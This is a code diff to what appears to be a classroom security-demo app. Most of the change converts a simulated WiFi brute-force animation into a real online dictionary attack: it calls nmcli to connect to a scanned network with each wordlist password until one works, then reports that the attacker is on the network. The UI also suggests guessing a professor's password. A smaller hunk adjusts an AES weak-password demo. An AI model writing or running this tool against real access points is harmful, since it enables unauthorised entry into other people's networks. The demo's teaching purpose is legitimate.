@@ -73,14 +73,29 @@ def get_proxy() -> MitmProxy:
 
 
 def load_wordlist() -> list[str]:
+    """Passwords in EXACT file order — line N is the Nth password the attack tries.
+    No reordering, no auto-appended entries: what you put on line 5 is attempt #5."""
     try:
-        with open(WORDLIST_PATH) as f:
-            words = [w.strip() for w in f if w.strip()]
+        with open(WORDLIST_PATH, encoding="utf-8", errors="replace") as f:
+            return [ln.strip() for ln in f if ln.strip()]
     except FileNotFoundError:
-        words = ["123456", "password", "qwerty", TARGET_PASSWORD]
-    if TARGET_PASSWORD not in words:
-        words.append(TARGET_PASSWORD)
-    return words
+        return ["123456", "password", "12345678", "qwerty"]
+
+
+def try_connect(ssid, pw, wait=8):
+    """One real nmcli connection attempt. Returns (connected, short_message)."""
+    try:
+        p = subprocess.run(["nmcli", "-w", str(wait), "dev", "wifi", "connect", ssid,
+                            "password", pw], capture_output=True, text=True, timeout=wait + 5)
+        out = ((p.stdout or "") + (p.stderr or "")).strip().lower()
+        ok = p.returncode == 0 and ("successfully" in out or "activated" in out)
+        return ok, (out.splitlines()[-1] if out else f"(nmcli exited {p.returncode})")
+    except FileNotFoundError:
+        return False, "nmcli not found"
+    except subprocess.TimeoutExpired:
+        return False, "timed out"
+    except Exception as exc:  # noqa: BLE001
+        return False, str(exc)
 
 
 def inject_css():
@@ -344,66 +359,74 @@ with tab0:
     else:
         st.caption("Click Scan to list the WiFi networks around you, then pick your target.")
 
-    st.markdown("### B. Brute-force the password")
+    st.markdown("### B. Try the password list (in order, until it connects)")
     words = load_wordlist()
-    st.caption(f"Loaded **{len(words)}** candidate passwords from `wordlist.txt`. "
-               f"The attack tries each until one works.")
-    if st.button("🚀 Start brute-force attack", type="primary", disabled=not ssid):
-        ph = st.empty()
-        start = time.time()
-        recent = []
-        found = None
-        for i, pw in enumerate(words, 1):
+    st.caption(f"Loaded **{len(words)}** passwords from `{WORDLIST_PATH}`, tried **top to "
+               f"bottom** — line N is the Nth attempt. **Open that file in any text editor "
+               f"and add your own guesses** (put your best guess for the professor on line 1 "
+               f"so it's tried first). Save, then click below.")
+
+    mode = st.radio("Attack mode", [
+        "🔴 Real — actually connect to the selected network with each password (nmcli)",
+        "🟡 Simulated — just animate on screen (no real connection)"],
+        key="wifi_mode",
+        help="Real mode is a genuine online dictionary attack: it dials the AP with every "
+             "password in order and stops the instant one works. Simulated mode only plays "
+             "the animation (use it with no AP around, or to rehearse).")
+    real = mode.startswith("🔴")
+
+    cset = st.columns(2)
+    n_try = cset[0].number_input("How many to try (from line 1)", min_value=1,
+                                 max_value=len(words), value=min(50, len(words)), step=10,
+                                 help="Real online attempts take a few seconds each, so start "
+                                      "small. Reorder the file to put likely guesses at the top.")
+    known = ""
+    if not real:
+        known = cset[1].text_input("(Simulated) which password is the right one?", value="",
+                                   help="For the animation to 'find' one, type the AP's real "
+                                        "password; leave blank to just run through the list.")
+
+    if st.button("🚀 Start the attack", type="primary", disabled=not ssid):
+        subset = words[:int(n_try)]
+        ph = st.empty(); start = time.time(); recent = []; found = None
+        for i, pw in enumerate(subset, 1):
+            if real:
+                ok, msg = try_connect(ssid, pw)
+            else:
+                ok, msg = (known.strip() != "" and pw == known.strip()), "simulated"
+                time.sleep(0.15)
             elapsed = time.time() - start
-            kps = i / max(elapsed, 0.001)
-            is_hit = (pw == TARGET_PASSWORD)
-            recent.append(f"  {'✓' if is_hit else '✗'}  {pw}")
-            recent = recent[-8:]
-            lines = [
-                "                 Aircrack-ng 1.7",
-                "",
-                f"      [{fmt(elapsed)}] {i}/{len(words)} keys tested ({kps:6.2f} k/s)",
-                "",
-                f"      Current passphrase: {pw}",
-                "",
-                "      Recent attempts:",
-                *recent,
-            ]
-            if is_hit:
-                lines += ["", f"      KEY FOUND! [ {pw} ]"]
+            recent.append(f"  {'✓' if ok else '✗'}  line {i:>3}: {pw}"); recent = recent[-10:]
+            lines = [f"      target SSID : {ssid}",
+                     f"      mode        : {'REAL (nmcli connect)' if real else 'SIMULATED'}",
+                     f"      [{fmt(elapsed)}] attempt {i}/{len(subset)}", "",
+                     f"      trying  ->  {pw}", "", "      recent:", *recent]
+            if ok:
+                lines += ["", f"      ✅ CONNECTED with: {pw}"]
             with ph.container():
-                term_block(f"brute-forcing  {ssid}", "\n".join(lines), running=not is_hit)
-            time.sleep(0.18)
-            if is_hit:
-                found = pw
-                break
+                term_block(f"dictionary attack on {ssid}", "\n".join(lines), running=not ok)
+            if ok:
+                found = pw; break
         if found:
             st.session_state["cracked_pw"] = found
             st.session_state["cracked_ssid"] = ssid
-            # now actually log in to the network with the recovered password
-            login_ph = st.empty()
-            with login_ph.container():
-                term_block(f"nmcli connect {ssid}",
-                           f'$ nmcli dev wifi connect "{ssid}" password "{found}"\nconnecting…',
-                           running=True)
-            ok, out = connect_wifi(ssid, found)
-            st.session_state["login_ok"] = ok
-            st.session_state["login_out"] = (
-                f'$ nmcli dev wifi connect "{ssid}" password "{found}"\n{out}')
-            with login_ph.container():
-                term_block(f"nmcli connect {ssid}", st.session_state["login_out"], running=False)
+            st.session_state["login_ok"] = real          # only 'real' mode truly joined
+        else:
+            st.session_state.pop("cracked_pw", None)
+            st.warning(f"None of the first {len(subset)} passwords worked. Add better guesses "
+                       f"to the top of `{WORDLIST_PATH}`, raise the count, or — if the password "
+                       f"is long & random — it isn't dictionary-crackable (the defensive lesson).")
 
     if st.session_state.get("cracked_pw"):
-        st.success(f"🔑 PASSWORD FOUND: **{st.session_state['cracked_pw']}**")
-        if "login_out" in st.session_state:
-            term_block(f"login to {st.session_state.get('cracked_ssid', ssid)}",
-                       st.session_state["login_out"])
-            if st.session_state.get("login_ok"):
-                st.success(f"🌐 Logged in — attacker is now ON the network "
-                           f"“{st.session_state.get('cracked_ssid', ssid)}”.")
-            else:
-                st.error("Login attempt failed. (Pick the network whose real password is "
-                         f"**{TARGET_PASSWORD}**, or update the password at the top of the file.)")
+        pw = st.session_state["cracked_pw"]
+        st.success(f"🔑 PASSWORD FOUND: **{pw}**")
+        if st.session_state.get("login_ok"):
+            st.success(f"🌐 Really connected — attacker is now ON the network "
+                       f"“{st.session_state.get('cracked_ssid', ssid)}”.")
+        else:
+            st.info(f"(Simulated hit.) To really join: "
+                    f"`nmcli dev wifi connect \"{st.session_state.get('cracked_ssid', ssid)}\" "
+                    f"password \"{pw}\"`.")
 
 # ---------------------------------------------------------------------------
 # PHASE 1 — GET IN THE MIDDLE
@@ -821,7 +844,9 @@ with tab5:
         st.markdown("### ② AES-256 with a WEAK PASSWORD — dictionary attack")
         st.caption("AES-256 is used correctly here; only the password is weak. "
                    "The attacker tries a word list — the cipher is never broken.")
-        words = load_wordlist()
+        # ensure the demo's planted password is in the candidate list even if it
+        # was removed from wordlist.txt (the file is a general famous-password list)
+        words = load_wordlist() + [TARGET_PASSWORD]
         salt = get_random_bytes(16)
         k = PBKDF2(TARGET_PASSWORD, salt, dkLen=32, count=50_000, hmac_hash_module=SHA256)
         enc = AES.new(k, AES.MODE_GCM)
